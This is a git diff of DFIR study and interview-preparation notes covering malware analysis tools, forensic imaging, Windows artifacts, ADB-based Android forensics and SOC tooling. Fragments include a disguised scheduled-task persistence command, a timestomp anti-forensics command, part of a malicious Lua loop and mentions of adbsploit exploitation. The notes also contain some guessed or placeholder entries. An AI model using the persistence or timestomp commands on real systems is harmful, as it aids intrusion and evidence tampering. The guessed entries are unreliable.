+### 🔍 Static Analysis (Structure-based)
 
 **Definition:** Examining malware without executing it, analyzing code structure, strings, and metadata.
+
+Examines source code, API calls, libraries without execution.
 
 **Ghidra:**
 - **Developer:** NSA (released as open source)
@@ -1316,6 +713,12 @@ https.proxy on
 - **Features:** Disassembler, decompiler, debugger, scripting engine
 - **Supported Formats:** PE, ELF, Mach-O, and many others
 - **Use Case:** Understanding malware functionality, finding vulnerabilities
+
+**IDA Pro:**
+- **Type:** Commercial disassembler
+- **Strengths:** Industry standard, extensive plugin ecosystem
+- **Features:** Advanced debugging, graph visualization
+- **Cost:** Expensive but powerful
 
 **OllyDbg:**
 - **Type:** 32-bit Windows debugger
@@ -1337,9 +740,11 @@ https.proxy on
 4. **Disassembly:** Converting machine code to assembly language
 5. **Code Flow:** Understanding program logic and functionality
 
-### ⚙️ Dynamic Analysis
+### ⚙️ Dynamic Analysis (Behavior-based)
 
 **Definition:** Executing malware in controlled environment to observe behavior.
+
+Observes malware execution in controlled environment.
 
 **Cuckoo Sandbox:**
 - **Type:** Automated malware analysis system
@@ -1353,11 +758,28 @@ https.proxy on
 - **Advantage:** No local infrastructure required
 - **Use Case:** Quick malware analysis, threat hunting
 
+**OllyDbg:**
+- **Use Case:** Manual dynamic analysis debugger
+
 **Dynamic Analysis Observations:**
 - **Network Behavior:** DNS queries, HTTP requests, C2 communication
 - **File System:** Created, modified, or deleted files
 - **Registry:** Changes to Windows registry keys
 - **Process Activity:** Child processes, memory usage, API calls
+
+### 📄 Document-Based Malware Analysis
+
+**Macro Malware:**
+- Runs behind any Microsoft document file
+- Embedded in Office documents (Word, Excel, PowerPoint)
+- Uses VBA (Visual Basic for Applications) macros
+- Auto-executes on document open (if macros enabled)
+- Common delivery vector for ransomware and trojans
+
+**Tools:**
+* **oletools** – Analyze Microsoft Office documents
+* **pdfid** – Identify suspicious PDF elements
+* **pdf-parser** – Extract PDF objects and streams
 
 ### 💥 HTA (HTML Application) Attacks
 
@@ -1412,11 +834,26 @@ Register-ScheduledTask -TaskName "WindowsUpdate" -Trigger $trigger -Action $acti
 - **T1059.001:** Command and Scripting Interpreter: PowerShell
 - **T1053.005:** Scheduled Task/Job: Scheduled Task
 
+### 🔑 Key Analysis Concepts
+
+**Debugger vs Decompiler:**
+* **Debugger** – Dynamic analysis tool that allows you to control and observe program execution in real-time (OllyDbg, x64dbg)
+* **Decompiler** – Static analysis tool that converts compiled machine code (binary) back into higher-level programming language like C, C++, Java (Ghidra, IDA Pro)
+
+**Key Artifacts:**
+- Registry modifications
+- File system changes
+- Network indicators
+- Process injection techniques
+- Persistence mechanisms
+
 ---
 
 ## 💾 Data Acquisition
 
 ### **Acquisition Types:**
+
+**Physical vs Digital Data Acquisition:**
 
 **📂 Logical Acquisition:**
 - **Definition:** Copying files and folders that are accessible by the operating system
@@ -1444,6 +881,15 @@ Register-ScheduledTask -TaskName "WindowsUpdate" -Trigger $trigger -Action $acti
 | **File Metadata** | ✅ Yes | ✅ Yes |
 | **Slack Space** | ❌ No | ✅ Yes |
 | **Legal Admissibility** | Limited | High |
+
+### 🛠️ Creating Forensic Images
+
+**Methods to create device images:**
+1. **FTK Imager** – GUI-based imaging tool
+2. **dd command** – `dd if=/dev/sda of=image.raw bs=4M`
+3. **Autopsy** – Built-in imaging capabilities
+4. **Guymager** – Linux GUI imaging
+5. **Mobile-specific tools** – Cellebrite, Oxygen Forensics
 
 ### 📦 Faraday Bag
 
@@ -1619,68 +1065,60 @@ Mitigations:
 
 ### **Comprehensive Forensics Toolkit:**
 
-**Autopsy**
-- **Purpose:** Open-source digital forensics platform
-- **Features:** Timeline analysis, keyword searching, email analysis, registry analysis
-- **Modules:** Hash lookup, GPS tracking, web activity analysis
-- **Best For:** Comprehensive case management and analysis
-- **Platform:** Windows, Linux, macOS
-- **Cost:** Free
-
-**FTK Imager**
-- **Purpose:** Evidence acquisition and basic analysis
-- **Features:** Forensic imaging, file preview, hash verification
-- **Formats:** E01, DD/RAW, AFF support
-- **Best For:** Creating forensic images and quick file examination
-- **Platform:** Windows
-- **Cost:** Free
-
-**Ghidra**
-- **Purpose:** Software reverse engineering framework
-- **Developer:** National Security Agency (NSA)
-- **Features:** Disassembler, decompiler, scripting, collaboration
-- **Languages:** Assembly, C, C++, Java, Python scripting
-- **Best For:** Malware analysis, vulnerability research
-- **Platform:** Cross-platform (Java-based)
-- **Cost:** Free
-
-**Velociraptor**
-- **Purpose:** Endpoint monitoring and digital forensics
-- **Features:** Real-time monitoring, artifact collection, hunting queries
-- **Deployment:** Agent-based or agentless
-- **Query Language:** VQL (Velociraptor Query Language)
-- **Best For:** Incident response, threat hunting, live forensics
-- **Platform:** Windows, Linux, macOS
-- **Cost:** Open source
-
-**X-Ways Forensics**
-- **Purpose:** Integrated computer forensics environment
-- **Features:** Disk imaging, file recovery, registry analysis, RAM analysis
-- **Strength:** Fast processing, extensive file format support
-- **Best For:** Professional forensic examinations
-- **Platform:** Windows
-- **Cost:** Commercial license required
-
-**Volatility**
-- **Purpose:** Memory forensics framework
-- **Features:** Process analysis, network connections, registry extraction from RAM
-- **Plugins:** Hundreds of analysis modules
-- **Best For:** RAM dump analysis, malware detection
-- **Platform:** Cross-platform
-- **Cost:** Free
-
 | Tool | Purpose | Platform | Cost | Best Use Case |
 |------|---------|----------|------|---------------|
 | Autopsy | Digital forensics platform | Cross-platform | Free | Complete case analysis |
 | FTK Imager | Evidence imaging | Windows | Free | Forensic imaging |
 | Ghidra | Reverse engineering | Cross-platform | Free | Malware analysis |
 | Velociraptor | Endpoint monitoring | Cross-platform | Free | Live forensics |
-| X-Ways | Professional forensics | Windows | Paid | Court cases |
-| Volatility | Memory analysis | Cross-platform | Free | RAM forensics |
+| Volatility 3 | RAM dump analysis | Cross-platform | Free | Memory forensics |
+| EXIFtool | Metadata extraction | Cross-platform | Free | Image forensics |
+| Andriller | Android forensics | Cross-platform | Free | Mobile device analysis |
+| Belkasoft | Mobile/computer forensics | Windows | Paid | Multi-platform investigations |
+| Magnet AXIOM | Digital investigation | Windows | Paid | Comprehensive analysis |
+| Cellebrite UFED | Mobile extraction | Windows | Paid | Professional mobile forensics |
+| Oxygen Forensics | Mobile forensics | Windows | Paid | Mobile and cloud analysis |
 
 ---
 
 ## 🖥️ Windows Security & Authentication
+
+### 🔐 Active Directory (AD)
+
+**What is Active Directory?**
+- Centralized authentication and authorization service
+- Manages users, computers, and resources in Windows networks
+- Directory service for Windows domain networks
+
+**Domain:**
+- Logical grouping of network objects (e.g., pcapworkshop.net)
+- Created in internal AD infrastructure
+- Central authentication point
+
+**Domain Controller:**
+- Server managing AD domain
+- Authenticates users and computers
+- Stores user credentials and policies
+- Handles permission changes across domain
+
+**Admin Operations:**
+- Login as admin directly, OR
+- Use domain controller for centralized management
+- Privilege escalation monitoring critical
+
+### 🎫 Authentication Protocols
+
+**Kerberos (KRB5)**
+- Primary network authentication protocol
+- Ticket-based authentication system
+- Default in Active Directory environments
+
+**Wireshark Analysis:**
+```
+Filter: kerberos.CNameString
+Purpose: Check network login attempts
+Protocol: KRB5
+```
 
 ### **Windows User Management:**
 
@@ -1771,9 +1209,27 @@ TCP    192.168.1.100:4444     203.0.113.50:80      ESTABLISHED    1234
 # Investigate process: tasklist /fi "PID eq 1234"
 ```
 
+### 📊 Critical Event IDs
+
+📄 [[Windows Event IDs Reference](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/plan/appendix-l--events-to-monitor)](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/plan/appendix-l--events-to-monitor)
+
+**Key Event IDs:**
+- **4624** – Successful logon
+- **4625** – Failed logon
+- **4648** – Logon using explicit credentials
+- **4672** – Special privileges assigned
+- **4688** – Process creation
+- **4698** – Scheduled task created
+- **4724** – Password reset attempt
+- **4732** – User added to security group
+- **1102** – Audit log cleared (red flag!)
+- **7045** – Service installed
+
 ---
 
 ## 🕵️ Anti-Forensics Techniques
+
+📄 [[Anti Forensics Github](https://github.com/MikeHorn-git/WAFS?tab=readme-ov-file)](https://github.com/MikeHorn-git/WAFS?tab=readme-ov-file)
 
 ### **What are Anti-Forensics?**
 Anti-forensics refers to attempts to negatively affect the existence, amount, and/or quality of evidence from a crime scene, or make the analysis and examination of evidence difficult or impossible to conduct.
@@ -1842,38 +1298,6 @@ timestomp -z "03/17/2004 14:00:25" C:\evidence\document.txt
 - **Full Disk Encryption:** BitLocker, VeraCrypt, FileVault
 - **Steganography:** Hiding data within images, audio, or video files
 - **Network Encryption:** VPNs, Tor network, encrypted messaging
-
-### **📄 Important Windows Event IDs for Forensics:**
-
-| Event ID | Description | Log Source | Forensic Value |
-|----------|-------------|------------|----------------|
-| **4624** | Successful logon | Security | User access tracking |
-| **4625** | Failed logon | Security | Brute force attempts |
-| **4648** | Logon using explicit credentials | Security | Privilege escalation |
-| **4672** | Special privileges assigned | Security | Admin access |
-| **4688** | Process creation | Security | Program execution |
-| **4698** | Scheduled task created | Security | Persistence mechanisms |
-| **4724** | Password reset attempt | Security | Account compromise |
-| **4732** | User added to security group | Security | Privilege changes |
-| **1102** | Audit log cleared | Security | Anti-forensics activity |
-| **7045** | Service installed | System | Malware persistence |
-
-**Event Log Analysis Example:**
-```xml
-<Event>
-  <System>
-    <EventID>4624</EventID>
-    <TimeCreated SystemTime="2024-01-15T14:30:25.123Z"/>
-    <Computer>WORKSTATION01</Computer>
-  </System>
-  <EventData>
-    <Data Name="SubjectUserName">john.smith</Data>
-    <Data Name="LogonType">2</Data>
-    <Data Name="IpAddress">192.168.1.100</Data>
-    <Data Name="WorkstationName">LAPTOP-USER01</Data>
-  </EventData>
-</Event>
-```
 
 ---
 
@@ -1988,6 +1412,32 @@ Linux is actually a **kernel** (the core component that manages system resources
 - **Limitations:** FAT32 has 4GB file size limit
 - **Forensic Value:** Simple structure, good for deleted file recovery
 
+### 📱 Mobile File Systems
+
+**Android:**
+- ext4 (userdata partition)
+- F2FS (Flash-Friendly File System)
+- YAFFS2 (older devices)
+
+**iOS:**
+- APFS (iOS 10.3+)
+- HFS+ (older iOS versions)
+
+**Mac:**
+- APFS (current default since macOS High Sierra)
+- HFS+ (legacy)
+- Case-sensitive variants
+
+### 🆚 NTFS vs FAT
+
+| Feature | NTFS | FAT32 |
+|---------|------|-------|
+| Max file size | 16 EB (theoretical) | 4 GB |
+| Permissions | Yes | No |
+| Encryption | Yes (EFS) | No |
+| Journaling | Yes | No |
+| Use case | Modern Windows | USB drives, compatibility |
+
 ### **File System Forensic Commands:**
 ```bash
 # List file systems and mount points
@@ -2043,12 +1493,15 @@ HKEY_CURRENT_CONFIG (HKCC)
 └── Current hardware profile (links to HKLM\SYSTEM)
 ```
 
-### **📝 Prefetch Files (.pf files)**
+### **📝 Prefetch Files (.pf files / .pa files)**
 
 **What are Prefetch Files?**
 Windows performance optimization feature that tracks application usage and speeds up program loading by pre-loading frequently used files.
 
 **Location:** `C:\Windows\Prefetch\`
+
+**Purpose:**
+Used to open or execute files fast. Keeps a record of the data which was previously opened.
 
 **File Naming Convention:**
 ```
@@ -2084,6 +1537,11 @@ Directories: 89
 Volume Info: C:\ (Serial: 12AB-34CD), D:\ (Serial: 56EF-78GH)
 ```
 
+**Limitations:**
+- Only last 128 executions (Windows 7/8)
+- Only last 1024 entries (Windows 10)
+- Can be disabled by attackers
+
 ### **🗝️ Registry Keys & NTUSER.DAT**
 
 **NTUSER.DAT Creation:**
@@ -2091,6 +1549,19 @@ Volume Info: C:\ (Serial: 12AB-34CD), D:\ (Serial: 56EF-78GH)
 - **Location:** `C:\Users\[Username]\NTUSER.DAT`
 - **Purpose:** Stores user-specific registry settings (HKEY_CURRENT_USER)
 - **Backup:** NTUSER.DAT.BAK created as backup copy
+
+**Registry Files Location:**
+```
+User-specific:
+C:\Users\[Username]\NTUSER.DAT (created at first login)
+
+System-wide:
+C:\Windows\System32\config\
+├── SYSTEM
+├── SOFTWARE
+├── SAM
+└── SECURITY
+```
 
 **Important Registry Locations for Forensics:**
 
@@ -2119,7 +1590,7 @@ HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\UserAssist
 ### **🗃️ ShellBags**
 
 **What are ShellBags?**
-Registry entries that store folder view preferences (size, position, icon view) to improve user experience when reopening folders.
+Windows uses the Shellbag keys to store user preferences for GUI folder display within Windows Explorer.
 
 **Forensic Significance:**
 - **Folder Access History:** Shows folders user has accessed
@@ -2160,6 +1631,27 @@ Forensic Value:
 - **ShellBags Explorer:** GUI tool by Eric Zimmerman
 - **sbag:** Command-line ShellBag parser
 - **Registry Explorer:** View raw registry data
+
+### 🗑️ Orphan Files
+
+**What are Orphan Files?**
+Those files which don't have proper path or memory address. They give us the reflection of those files which were present previously.
+
+**Forensic Significance:**
+- Indicate deleted or hidden files
+- Found in unallocated space
+- Require disk image for recovery
+- Help reconstruct deleted data
+
+**Autopsy Limitations:**
+- **Logical sources (.tar archives):** Autopsy treats them like folders of extracted files
+  - No unallocated space in .tar — just structured container of existing files
+  - Autopsy can't find orphan files — they aren't in the tar
+  - "Picture Analyzer" and "Extension Mismatch Detector" modules still work
+  - "Orphan Files" node will never appear for logical backups
+
+**Bottom Line:**
+To get orphan/deleted file recovery, you need a **disk image (.E01, .dd, etc.)** from the original system, NOT a .tar logical backup.
 
 ---
 
@@ -2438,6 +1930,45 @@ Timeline Reconstruction:
 - Jan 16: Project folder deleted (potential evidence destruction)
 ```
 
+### 📈 Timeline Analysis
+
+**What is Timeline Analysis?**
+- Chronological reconstruction of events
+- Correlates multiple artifact sources
+- Establishes sequence of user/system activities
+- Critical for incident response
+
+**Sources for Timeline:**
+- File system timestamps (MAC times)
+- Event logs
+- Prefetch files
+- Registry LastWrite times
+- Browser history
+- Network logs
+
+**Tools:**
+- Plaso/log2timeline
+- Autopsy timeline feature
+- X-Ways timeline
+
+### 💾 RAM Dump Analysis
+
+**Methods to capture RAM:**
+1. **FTK Imager** – Live memory capture
+2. **Magnet RAM Capture** – Free tool
+3. **WinPmem** – Open-source dumper
+4. **DumpIt** – Simple command-line tool
+
+**Analysis with Volatility 3:**
+```bash
+# Basic commands
+vol.py -f memory.dmp windows.info          # Image info
+vol.py -f memory.dmp windows.pslist        # Running processes
+vol.py -f memory.dmp windows.pstree        # Process tree
+vol.py -f memory.dmp windows.netscan       # Network connections
+vol.py -f memory.dmp windows.cmdline       # Command line arguments
+```
+
 ### **💾 Linux Swap Memory**
 
 **What is Swap Memory?**
@@ -2519,6 +2050,70 @@ Timeline Correlation:
 
 ---
 
+## 💻 System Internals & Memory Concepts
+
+### 🔄 Processes, Threads, and Handlers
+
+**Every task consists of multiple processes.**
+
+**Components:**
+* **Process** – Independent execution unit with its own memory space
+* **Thread** – Lightweight execution unit within a process (shares process memory)
+* **Handler** – Code that responds to events or exceptions
+
+**Difference between Multi-tasking and Multi-processing:**
+* **Multi-tasking** – Multiple tasks sharing single CPU (switches between them)
+* **Multi-processing** – Multiple processes on multiple CPUs (true parallel processing)
+
+### 💾 Memory Overflow Types
+
+**What's the difference between Stack Overflow and Heap Overflow?**
+
+**Stack Overflow:**
+- Happens in stack memory (LIFO - Last In First Out)
+- Caused by exceeding stack size (deep recursion, large local variables)
+- Fixed, limited size (typically 1-8 MB)
+- Fast allocation/deallocation
+
+**Heap Overflow:**
+- Happens in heap memory (dynamic allocation)
+- Caused by buffer overflow in dynamically allocated memory
+- Large, flexible size
+- Slower allocation
+
+**How this expression would process:**
+```
+(a+x)*c^d/e
+
+Order of processing:
+1. (a+x) - parentheses first
+2. c^d - exponentiation
+3. result * result - multiplication
+4. result / e - division
+```
+
+### 🔧 CPU Registers in Malware Analysis
+
+**What are Registers?**
+Small, fast storage locations in the CPU used during program execution.
+
+**Common Registers:**
+* **EAX** – Accumulator (arithmetic, return values)
+* **EBX** – Base register (pointer to data)
+* **ECX** – Counter (loops)
+* **EDX** – Data register (I/O operations)
+* **ESI** – Source Index (memory operations)
+* **EDI** – Destination Index (memory operations)
+* **ESP** – Stack Pointer
+* **EBP** – Base Pointer
+* **EIP** – Instruction Pointer (next instruction)
+
+**Tools:**
+- Ghidra, IDA Pro (decompilers for static analysis)
+- OllyDbg, x64dbg (debuggers for dynamic analysis)
+
+---
+
 ## 🐍 Lua Programming Language
 
 ### **What is Lua?**
@@ -2549,6 +2144,10 @@ Timeline Correlation:
 - **VLC Media Player:** Extension scripting
 - **Nginx:** Web server configuration (OpenResty)
 - **Redis:** Database scripting
+
+**Compiler Concepts:**
+- **Lex** – Lexical analyzer (tokenizer)
+- **Yacc** – Parser generator (Yet Another Compiler Compiler)
 
 **Example Legitimate Lua Script:**
 ```lua
@@ -2672,8 +2271,6 @@ while true do
     socket.sleep(300)  -- 300 seconds = 5 minutes
 end
 ```
-
-### **🔍 Detecting Malicious Lua:**
 
 ### **🔍 Detecting Malicious Lua:**
 
@@ -2885,11 +2482,163 @@ r2 -A malware.exe
 # Inside r2: aaa (analyze all), pdf (print disassembly function)
 ```
 
+### 🌐 Internet-Scale Intelligence
+
+**Shodan:**
+- Search engine for Internet-connected devices
+- Find exposed services, cameras, databases
+- Security assessment
+- 🔗 [[Shodan.io](https://www.shodan.io/)](https://www.shodan.io/)
+
+**Use Cases:**
+- Identify exposed assets
+- IoT device discovery
+- Vulnerability assessment
+- Threat intelligence
+
 ---
 
-## 📱 Mobile Security Concepts
+## 📱 Mobile Forensics
 
-### **🔋 WakeLock Abuse**
+### 🤖 Android Forensics
+
+**Emulator vs Simulator:**
+* **Emulator** – Replicates both hardware AND software (full device behavior)
+* **Simulator** – Replicates software only (limited functionality)
+
+### 📦 APK vs EXE Architecture
+
+**APK (Android Package):**
+- Actually a **ZIP file** (rename .apk → .zip to extract)
+- Contains:
+  - `classes.dex` – Dalvik Executable (bytecode)
+  - AndroidManifest.xml
+  - Resources (images, layouts)
+  - Native libraries (.so files)
+- Runs in **DVM (Dalvik Virtual Machine)** or ART runtime
+- Platform-independent bytecode
+- Memory addresses assigned at runtime
+
+**EXE (Windows Executable):**
+- **Compiled binary** (native machine code)
+- Platform-specific (x86/x64)
+- Direct memory addressing
+- No virtual machine needed
+
+**Key Difference:**
+- APK = Packed/archived format
+- EXE = Compiled format
+- APK runs in VM, EXE runs directly on hardware
+
+### 🛠️ Android Forensics Tools
+
+**Primary Tools:**
+1. **Andriller** – [[GitHub](https://github.com/den4uk/andriller)](https://github.com/den4uk/andriller)
+   - Android data extraction
+   - Password cracking
+   - Decryption utilities
+
+2. **Belkasoft Evidence Center**
+   - Mobile and computer forensics
+   - Belka GPT integration for analysis
+
+3. **Magnet AXIOM**
+   - Comprehensive mobile forensics
+   - Cloud data acquisition
+
+4. **Cellebrite UFED**
+   - Industry standard
+   - Physical and logical extraction
+   - Bypass lock screens
+
+5. **Oxygen Forensics**
+   - OS forensic analysis
+   - Cloud extraction
+
+### 🔧 ADB (Android Debug Bridge)
+
+**Installation:**
+🔗 [[Install ADB Guide](https://www.xda-developers.com/install-adb-windows-macos-linux/)](https://www.xda-developers.com/install-adb-windows-macos-linux/)
+
+**Essential ADB Commands:**
+```bash
+# Device Connection
+adb devices                    # List connected devices
+adb connect <ip>:<port>        # Wireless connection
+adb disconnect                 # Disconnect device
+
+# Wireless Setup
+adb pair <ip>:<port>           # Pair device wirelessly
+adb connect <ip>:<port>        # Connect after pairing
+
+# File Operations
+adb pull /sdcard/file.txt      # Copy from device
+adb push file.txt /sdcard/     # Copy to device
+
+# Backup/Restore
+adb backup -all -f backup.ab   # Create full backup
+adb restore backup.ab          # Restore backup
+
+# Shell Access
+adb shell                      # Interactive shell
+adb shell ls /data/data/       # Execute single command
+
+# Installation
+adb install app.apk            # Install APK
+adb uninstall com.package      # Uninstall app
+
+# Logging
+adb logcat                     # View device logs
+adb logcat -c                  # Clear logs
+
+# Device Info
+adb shell getprop              # Device properties
+adb shell dumpsys battery      # Battery info
+```
+
+### 🔓 Mobile Exploitation
+
+**adbsploit:**
+- Similar to Metasploit for Android
+- Exploit framework for ADB-enabled devices
+- Requires debugging enabled
+
+**WakeLock Abuse:**
+- Prevents device from sleeping
+- Malware persistence technique
+- Battery drain indicator
+
+### 📱 Mobile Forensics Tasks
+
+**Standard Investigation Tasks:**
+1. Execute ADB commands on device (wired/wireless)
+2. Create forensic image/backup of Android device
+3. Exploit Android device using adbsploit (in controlled environment)
+4. Analyze and backup device using Andriller
+
+### 📚 Mobile Forensics Resources
+
+**🔗 XDA Forums** – [[XDA Developers](https://www.xda-developers.com/)](https://www.xda-developers.com/)
+- Best resource for mobile forensics
+- Latest Android updates and exploits
+- Community-driven knowledge base
+- ADB cheatsheets and tutorials
+
+### 🚁 Drone Forensics
+
+**GEO Coordinates Extraction:**
+- **Source:** `.dat` files from drone flight logs
+- Contains GPS coordinates, altitude, timestamps
+- Flight path reconstruction
+- Pilot location identification
+
+**Key Artifacts:**
+- Flight logs
+- SD card data
+- Controller connection logs
+- WiFi/Bluetooth pairing records
+
+### 🔋 WakeLock Abuse
 
 **What is WakeLock?**
 WakeLock is an Android power management feature that allows applications to keep the device CPU, screen, or other components active even when the user is not actively using the device.
@@ -3006,7 +2755,7 @@ python historian.py battery_dump.txt > battery_analysis.html
 - **Thermal Issues:** Device heating due to constant CPU usage
 - **Performance Degradation:** Slow device response due to resource exhaustion
 
-### **📦 APK Manipulation**
+### 📦 APK Manipulation
 
 **What is APK Manipulation?**
 The process of modifying Android Application Package (APK) files to inject malicious code, bypass security measures, or alter application behavior.
@@ -3143,6 +2892,362 @@ adb shell inotifywait -m -r /sdcard /data/data/com.suspicious.app
 
 ---
 
+## 🌐 Network Forensics
+
+### 📊 Traffic Analysis Tools
+
+**tcpdump (Linux):**
+```bash
+tcpdump -i eth0                    # Capture on eth0
+tcpdump -i eth0 -w capture.pcap    # Write to file
+tcpdump -r capture.pcap            # Read from file
+tcpdump -i eth0 port 80            # Filter by port
+```
+
+**NetworkMiner (Windows):**
+- Passive network sniffer
+- Extracts files from PCAP
+- OS fingerprinting
+- Credential extraction
+
+**Wireshark:**
+- GUI packet analyzer
+- Deep protocol inspection
+- Display filters for analysis
+
+### 🔍 Wireshark Display Filters
+
+**Categorized Cheatsheet:**
+
+**Generally Used:**
+```
+ip.addr == 192.168.1.1         # Specific IP
+tcp.port == 80                 # HTTP traffic
+dns                            # DNS queries
+http                           # HTTP traffic
+tcp.stream eq 0                # Follow TCP stream
+```
+
+**Forensics-Specific:**
+```
+http.request                   # HTTP requests only
+kerberos.CNameString           # Network authentication (Kerberos)
+smb2                           # SMB file sharing
+ftp-data                       # FTP data transfers
+http.request.method == "POST"  # POST requests
+http contains "password"       # Credential leakage
+```
+
+**Security Analysis:**
+```
+tcp.flags.syn==1 and tcp.flags.ack==0  # SYN scan detection
+tcp.analysis.retransmission            # Network issues
+icmp.type == 8                         # ICMP echo (ping)
+arp                                    # ARP traffic (poisoning detection)
+```
+
+**Malware Traffic Analysis:**
+Reference: [[malware-traffic-analysis.net](https://malware-traffic-analysis.net/)](https://malware-traffic-analysis.net)
+
+### 🌐 HTTP Request Flow
+
+**User Action → HTTP Request:**
+1. User clicks link/button
+2. HTTP request generated from client system
+3. Request sent to server (can be filtered: `http.request`)
+4. Server processes and responds
+5. Response sent back to client
+
+**Firewall Analysis:**
+- Filter outbound traffic: `http.request`
+- Monitor unusual destinations
+- Check for data exfiltration patterns
+
+---
+
+## 🏢 Enterprise Security
+
+### 🏗️ Network Infrastructure
+
+**Username and Password Creation in Networks:**
+- Centralized through Active Directory
+- Password policies enforced via GPO (Group Policy Objects)
+- Complexity requirements
+- Expiration policies
+
+**Domain Components:**
+- Domain Name: `company.net`
+- Domain Controller: Central authentication server
+- Organizational Units (OUs): Logical groupings
+- Group Policy: Centralized configuration
+
+### 🎓 Career Development
+
+**OEM Certifications:**
+- More valuable than graduation alone
+- Vendor-specific training (Palo Alto, Cisco, Fortinet)
+- Helps entry into enterprise security companies
+- Demonstrates practical skills
+
+**Vendor List Management:**
+- Track approved security vendors
+- Maintain vendor contacts
+- Document approved solutions
+- Compliance tracking
+
+---
+
+## 🎯 SOC Operations
+
+### 🔴 SOC vs NOC
+
+**SOC (Security Operations Center):**
+- Monitors security events
+- Incident response
+- Threat detection and analysis
+- Security tool management
+
+**NOC (Network Operations Center):**
+- Monitors network performance
+- Uptime and availability
+- Bandwidth management
+- Tools: Zabbix, PRTG, Nagios
+
+### 🛡️ SIEM Systems
+
+**What is SIEM?**
+- Security Information and Event Management
+- Centralizes log collection and analysis
+- Real-time threat detection
+- Compliance reporting
+
+**Popular SIEM Solutions:**
+* **Wazuh** – Open-source SIEM/XDR
+* **IBM QRadar** – Enterprise SIEM
+* **Splunk** – Log management and SIEM
+* **ELK Stack** – Elasticsearch, Logstash, Kibana
+
+**Agent vs Agentless:**
+* **Agent-based:**
+  - Software installed on endpoints
+  - More detailed data collection
+  - Higher resource usage
+  - Better visibility
+
+* **Agentless:**
+  - No software installation
+  - Uses protocols (WMI, SSH, SNMP)
+  - Less invasive
+  - Limited visibility
+
+### 🤖 SOAR (Security Orchestration, Automation, and Response)
+
+**SOAR vs SIEM:**
+- **O (Orchestration)** – Connects multiple security tools
+- **A (Automation)** – Automates repetitive tasks
+- **R (Response)** – Automated incident response workflows
+
+**SOAR Platform: Shuffle**
+- Open-source SOAR platform
+- Integration with Wazuh
+- Playbook automation
+- Incident response workflows
+
+**Shuffle + Wazuh Integration:**
+- Automated alert triage
+- Enrichment workflows
+- Automated containment actions
+- Custom playbooks
+
+### 🎯 [MITRE ATT&CK](https://attack.mitre.org/) Framework
+
+**Essential for SOC:**
+- Adversary tactics and techniques
+- Threat intelligence mapping
+- Detection gap analysis
+- Incident investigation framework
+- 🔗 [MITRE ATT&CK](https://attack.mitre.org/)
+
+**Basic Necessity:**
+- Understand attack lifecycle
+- Map detections to techniques
+- Communicate with common language
+- Threat hunting methodology
+
+---
+
+## 🔍 DFIR Interview Preparation
+
+### 📋 Core DFIR Concepts
+
+**1. Chain of Custody**
+- Documentation of evidence handling
+- Prevents tampering accusations
+- Legal admissibility requirement
+
+**2. Physical vs Digital Data Acquisition**
+- Physical: Bit-by-bit disk copy
+- Digital/Logical: File-level copy
+- Trade-offs: speed vs completeness
+
+**3. GPT vs MBR**
+| Feature | GPT | MBR |
+|---------|-----|-----|
+| Max partitions | 128 | 4 primary |
+| Max disk size | 9.4 ZB | 2 TB |
+| Redundancy | Backup partition table | Single table |
+| UEFI support | Yes | Limited |
+
+**4. RAM Dump Methods (FTK Imager)**
+- Method 1: FTK Imager GUI capture
+- Method 2: Command-line capture
+- Method 3: Remote memory capture (FTK Enterprise)
+
+**5. RAM Dump Analysis (Volatility 3)**
+```bash
+# Essential commands for interviews
+vol.py -f memory.dmp windows.info      # System info
+vol.py -f memory.dmp windows.pslist    # Process list
+vol.py -f memory.dmp windows.pstree    # Process hierarchy
+vol.py -f memory.dmp windows.netscan   # Network connections
+vol.py -f memory.dmp windows.cmdline   # Commands executed
+```
+
+**6. Static vs Dynamic Analysis**
+- **Static (Structure-based):**
+  - Source code analysis
+  - API calls inspection
+  - Library analysis
+  - Tools: Ghidra, IDA Pro
+
+- **Dynamic (Behavior-based):**
+  - Network analysis
+  - Sandbox execution
+  - API monitoring
+  - Tools: Cuckoo, OllyDbg
+
+**7. RT Facts (Artifacts)**
+- RT likely means "Runtime Artifacts" or key forensic artifacts
+- Common artifacts: registry keys, prefetch, event logs, timeline data
+
+**8. Timeline Analysis**
+- Chronological event reconstruction
+- Correlating multiple data sources
+- MAC times (Modified, Accessed, Changed)
+- Super timeline creation (Plaso)
+
+**9. ShellBags**
+- Track folder access history
+- Persist after deletion
+- Registry location: `HKCU\Software\Microsoft\Windows\Shell`
+- Show remote folder access
+
+**10. [Question Blank - Fill Based on Interview Context]**
+
+**11. NTFS (New Technology File System)**
+- Default Windows file system
+- Features: permissions, encryption, journaling, compression
+- Master File Table (MFT) – Critical for forensics
+- Alternate Data Streams (ADS) – Data hiding
+
+**12. Creating Forensic Images**
+- **FTK Imager** – GUI tool
+- **dd** – `dd if=/dev/sda of=image.dd bs=4M`
+- **Guymager** – Linux GUI imaging
+- **Verification:** Hash comparison (MD5/SHA256)
+
+### 📁 File System Knowledge
+
+**Android File Systems:**
+- ext4 (most common for userdata)
+- F2FS (Flash-Friendly File System)
+- YAFFS2 (older devices)
+
+**Mac File Systems:**
+- APFS (current default)
+- HFS+ (legacy)
+- Case-sensitive variants
+
+**iOS File Systems:**
+- APFS (iOS 10.3+)
+- HFS+ (older iOS versions)
+
+### 🗝️ Registry Analysis
+
+**What is Windows Registry?**
+- Hierarchical database of Windows settings
+- Stores user/system configurations
+- Critical for forensics investigations
+
+**Class Information:**
+- Registry key classes
+- CLSID (Class Identifier) for COM objects
+- ShellBags class data
+
+**Registry Analysis Tools:**
+- Registry Explorer (Eric Zimmerman)
+- RegRipper
+- Registry Decoder
+
+### 📸 EXIF Data
+
+**What is EXIF?**
+- Exchangeable Image File Format
+- Metadata embedded in images
+- Contains: GPS, camera settings, timestamps, device info
+
+**Extraction Tool:**
+- **EXIFtool** – [[Download](https://exiftool.org/)](https://exiftool.org/)
+
+```bash
+exiftool image.jpg               # View all EXIF
+exiftool -GPS* image.jpg         # GPS data only
+exiftool -all= image.jpg         # Remove all metadata
+```
+
+### 🦠 Malware Knowledge
+
+**Malware Types:**
+- **Trojan** – Disguised malware
+- **Keylogger** – Records keystrokes
+- **Cryptominer** – Uses resources for mining
+- **Ransomware** – Encrypts files for ransom
+- **RAT** – Remote Access Trojan
+
+**Document-Based Malware:**
+- Malicious macros in Office docs
+- PDF exploits
+- Tools: oletools, pdfid, pdf-parser
+
+### 🔧 Forensic Tools Knowledge
+
+**OS Forensics Tools:**
